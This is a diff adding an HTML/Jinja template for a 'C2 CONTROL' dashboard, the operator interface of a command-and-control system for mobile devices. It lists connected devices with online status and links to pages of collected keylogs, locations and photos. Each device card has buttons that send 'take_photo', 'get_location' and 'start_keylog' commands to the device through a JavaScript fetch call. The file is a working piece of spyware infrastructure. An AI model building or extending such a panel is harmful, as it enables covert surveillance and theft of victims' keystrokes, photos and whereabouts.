@@ -1,0 +1,411 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>C2 Dashboard - Command & Control</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, sans-serif;
+        }
+        
+        body {
+            background: #f5f5f5;
+        }
+        
+        .navbar {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            padding: 1rem 2rem;
+            color: white;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+        }
+        
+        .nav-brand {
+            font-size: 1.5rem;
+            font-weight: bold;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .nav-links {
+            display: flex;
+            gap: 20px;
+        }
+        
+        .nav-links a {
+            color: white;
+            text-decoration: none;
+            padding: 8px 16px;
+            border-radius: 5px;
+            transition: background 0.3s;
+        }
+        
+        .nav-links a:hover, .nav-links a.active {
+            background: rgba(255,255,255,0.2);
+        }
+        
+        .logout-btn {
+            background: rgba(255,255,255,0.2);
+            padding: 8px 16px;
+            border-radius: 5px;
+            color: white;
+            text-decoration: none;
+        }
+        
+        .stats-container {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 20px;
+            padding: 2rem;
+        }
+        
+        .stat-card {
+            background: white;
+            padding: 1.5rem;
+            border-radius: 10px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            display: flex;
+            align-items: center;
+            gap: 20px;
+        }
+        
+        .stat-icon {
+            font-size: 2.5rem;
+        }
+        
+        .stat-info h3 {
+            color: #666;
+            font-size: 0.9rem;
+            margin-bottom: 5px;
+        }
+        
+        .stat-info .stat-number {
+            font-size: 2rem;
+            font-weight: bold;
+            color: #333;
+        }
+        
+        .main-content {
+            padding: 0 2rem 2rem 2rem;
+        }
+        
+        .section-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 1.5rem;
+        }
+        
+        .section-header h2 {
+            color: #333;
+        }
+        
+        .refresh-btn {
+            background: #667eea;
+            color: white;
+            border: none;
+            padding: 8px 16px;
+            border-radius: 5px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+        }
+        
+        .devices-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(350px, 1fr));
+            gap: 20px;
+        }
+        
+        .device-card {
+            background: white;
+            border-radius: 10px;
+            padding: 1.5rem;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            transition: transform 0.2s;
+        }
+        
+        .device-card:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 20px rgba(0,0,0,0.15);
+        }
+        
+        .device-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 15px;
+        }
+        
+        .device-name {
+            font-size: 1.2rem;
+            font-weight: bold;
+            color: #333;
+        }
+        
+        .status-badge {
+            padding: 4px 8px;
+            border-radius: 12px;
+            font-size: 0.8rem;
+            font-weight: 500;
+        }
+        
+        .status-online {
+            background: #c8e6c9;
+            color: #2e7d32;
+        }
+        
+        .status-offline {
+            background: #ffcdd2;
+            color: #c62828;
+        }
+        
+        .device-info {
+            margin-bottom: 15px;
+        }
+        
+        .info-row {
+            display: flex;
+            justify-content: space-between;
+            padding: 5px 0;
+            border-bottom: 1px solid #eee;
+        }
+        
+        .info-label {
+            color: #666;
+        }
+        
+        .info-value {
+            font-weight: 500;
+            color: #333;
+        }
+        
+        .command-buttons {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 10px;
+            margin-top: 15px;
+        }
+        
+        .cmd-btn {
+            padding: 8px;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 0.9rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 5px;
+            transition: all 0.2s;
+        }
+        
+        .cmd-btn-photo {
+            background: #e3f2fd;
+            color: #1976d2;
+        }
+        
+        .cmd-btn-location {
+            background: #e8f5e8;
+            color: #388e3c;
+        }
+        
+        .cmd-btn-keylog {
+            background: #fff3e0;
+            color: #f57c00;
+        }
+        
+        .cmd-btn-ping {
+            background: #f3e5f5;
+            color: #7b1fa2;
+        }
+        
+        .cmd-btn:hover {
+            opacity: 0.9;
+            transform: scale(0.98);
+        }
+        
+        .view-details {
+            display: block;
+            text-align: center;
+            margin-top: 15px;
+            padding: 8px;
+            background: #f5f5f5;
+            color: #333;
+            text-decoration: none;
+            border-radius: 5px;
+            font-size: 0.9rem;
+        }
+        
+        .empty-state {
+            text-align: center;
+            padding: 3rem;
+            background: white;
+            border-radius: 10px;
+            color: #999;
+        }
+    </style>
+</head>
+<body>
+    <nav class="navbar">
+        <div class="nav-brand">
+            <span>🎯 C2 CONTROL</span>
+        </div>
+        <div class="nav-links">
+            <a href="/dashboard" class="active">Dashboard</a>
+            <a href="/keylogs">Keylogs</a>
+            <a href="/locations">Locations</a>
+            <a href="/photos">Photos</a>
+        </div>
+        <a href="/logout" class="logout-btn">Logout</a>
+    </nav>
+    
+    <div class="stats-container">
+        <div class="stat-card">
+            <div class="stat-icon">📱</div>
+            <div class="stat-info">
+                <h3>Total Devices</h3>
+                <div class="stat-number">{{ total_devices }}</div>
+            </div>
+        </div>
+        
+        <div class="stat-card">
+            <div class="stat-icon">🟢</div>
+            <div class="stat-info">
+                <h3>Online Now</h3>
+                <div class="stat-number">{{ online_devices }}</div>
+            </div>
+        </div>
+        
+        <div class="stat-card">
+            <div class="stat-icon">📨</div>
+            <div class="stat-info">
+                <h3>Total Commands</h3>
+                <div class="stat-number">{{ total_commands }}</div>
+            </div>
+        </div>
+        
+        <div class="stat-card">
+            <div class="stat-icon">⚡</div>
+            <div class="stat-info">
+                <h3>Active Now</h3>
+                <div class="stat-number">{{ online_devices }}</div>
+            </div>
+        </div>
+    </div>
+    
+    <div class="main-content">
+        <div class="section-header">
+            <h2>📱 Connected Devices</h2>
+            <button class="refresh-btn" onclick="location.reload()">
+                🔄 Refresh
+            </button>
+        </div>
+        
+        {% if devices %}
+        <div class="devices-grid">
+            {% for device_id, device in devices.items() %}
+            <div class="device-card">
+                <div class="device-header">
+                    <span class="device-name">{{ device.name }}</span>
+                    <span class="status-badge {% if device.status == 'online' %}status-online{% else %}status-offline{% endif %}">
+                        {{ device.status }}
+                    </span>
+                </div>
+                
+                <div class="device-info">
+                    <div class="info-row">
+                        <span class="info-label">Device ID</span>
+                        <span class="info-value">{{ device_id }}</span>
+                    </div>
+                    <div class="info-row">
+                        <span class="info-label">Type</span>
+                        <span class="info-value">{{ device.type }}</span>
+                    </div>
+                    <div class="info-row">
+                        <span class="info-label">Last Seen</span>
+                        <span class="info-value">{{ device.last_seen.split('T')[0] }} {{ device.last_seen.split('T')[1][:8] }}</span>
+                    </div>
+                    <div class="info-row">
+                        <span class="info-label">Commands</span>
+                        <span class="info-value">{{ device.commands_received }} sent / {{ device.commands_completed }} done</span>
+                    </div>
+                </div>
+                
+                <div class="command-buttons">
+                    <button class="cmd-btn cmd-btn-photo" onclick="sendCommand('{{ device_id }}', 'take_photo')">
+                        📸 Photo
+                    </button>
+                    <button class="cmd-btn cmd-btn-location" onclick="sendCommand('{{ device_id }}', 'get_location')">
+                        📍 Location
+                    </button>
+                    <button class="cmd-btn cmd-btn-keylog" onclick="sendCommand('{{ device_id }}', 'start_keylog')">
+                        🔑 Start Keylog
+                    </button>
+                    <button class="cmd-btn cmd-btn-ping" onclick="sendCommand('{{ device_id }}', 'ping')">
+                        📡 Ping
+                    </button>
+                </div>
+                
+                <a href="/device/{{ device_id }}" class="view-details">
+                    View Details →
+                </a>
+            </div>
+            {% endfor %}
+        </div>
+        {% else %}
+        <div class="empty-state">
+            <div style="font-size: 3rem; margin-bottom: 1rem;">📱</div>
+            <h3>No Devices Connected</h3>
+            <p>Waiting for devices to register...</p>
+        </div>
+        {% endif %}
+    </div>
+    
+    <script>
+        function sendCommand(deviceId, command) {
+            let params = {};
+            
+            if (command === 'take_photo') {
+                params = { camera: 'back', quality: 'high' };
+            } else if (command === 'start_keylog') {
+                params = { duration: 60 };
+            }
+            
+            fetch(`/api/command/${deviceId}`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    command: command,
+                    params: params,
+                    source: 'dashboard'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if (data.success) {
+                    alert(`✅ Command sent! ID: ${data.command_id}`);
+                } else {
+                    alert(`❌ Error: ${data.error}`);
+                }
+            })
+            .catch(error => {
+                alert('❌ Failed to send command');
+            });
+        }
+        
+        // Auto-refresh every 30 seconds
+        setTimeout(() => location.reload(), 30000);
+    </script>
+</body>
+</html>
